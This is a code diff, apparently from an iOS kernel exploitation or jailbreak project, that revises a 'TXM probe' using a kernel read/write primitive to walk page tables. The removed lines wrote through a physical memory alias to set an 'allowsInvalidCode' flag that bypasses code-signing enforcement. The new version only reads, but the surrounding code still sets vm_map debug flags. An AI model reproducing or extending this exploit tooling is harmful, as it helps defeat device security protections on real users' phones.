@@ -297,7 +297,7 @@ static void P1nPostExecTests(uint64_t mapAddr) {
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      TXMP1_LOG(@"TXMP1 PROBE START v1n (page-table permission walk + aperture alias direct allowsInvalidCode write)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1o (read-only page-table walk + aperture alias verification)");
       int st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
       if (st != KRWStatusOK) {
           TXMP1_LOG(@"krw_init failed cleanly: %@", krw_last_error());
@@ -392,21 +392,10 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           uint8_t allowAfter = 0;
           TXMP1Read(txmAS + 0x30, &allowAfter, 1);
           BOOL directWriteAttempted = NO;
-          if (readViaAliasOK && viaAliasQ == origQAllow && aliasTx0 == origTx0) {
-              directWriteAttempted = YES;
-              uint64_t newQ = (origQAllow & ~0xffULL) | 1ULL;
-              // Only do direct physical-alias write if either alias PTE or txmAS PTE shows EL1 RW, OR always try once (safe on RW)
-              int ws = krw_kwrite64_exact_noreadback(aliasAllowAddr, newQ);
-              uint64_t afterAliasQ = 0, afterNormQ = 0;
-              TXMP1Read(aliasAllowAddr, &afterAliasQ, 8);
-              TXMP1Read(txmAS + 0x30, &afterNormQ, 8);
-              uint8_t abByte = 0; TXMP1Read(txmAS + 0x30, &abByte, 1);
-              allowAfter = abByte;
-              TXMP1_LOG(@"DIRECT WRITE result ws=%d afterAliasQ=%#llx afterNormQ=%#llx allowByte=%u (expected low byte 1, origQ=%#llx)",
-                        ws, (unsigned long long)afterAliasQ, (unsigned long long)afterNormQ, allowAfter, (unsigned long long)origQAllow);
-          } else {
-              TXMP1_LOG(@"DIRECT WRITE skipped (alias verify mismatch) directAttempted=%d", directWriteAttempted);
-          }
+          // v1o (read-only walk): do NOT write to alias or txmAS here; report whether alias PTE is EL1 RW.
+          BOOL aliasRW = (wAlias.ok && ((wAlias.l3 >> 6) & 3) == 0);
+          TXMP1_LOG(@"READONLY CHECK aliasRW=%d txmAS_RW=%d aliasMatch=%d (direct write skipped in v1o)",
+                    aliasRW, (wTx.l3 >> 6) & 3, (readViaAliasOK && viaAliasQ == origQAllow && aliasTx0 == origTx0));
 
           // Set vm_map debug flags if allowByte==1 (ordinary RW vm_map struct)
           if (allowAfter & 1) {
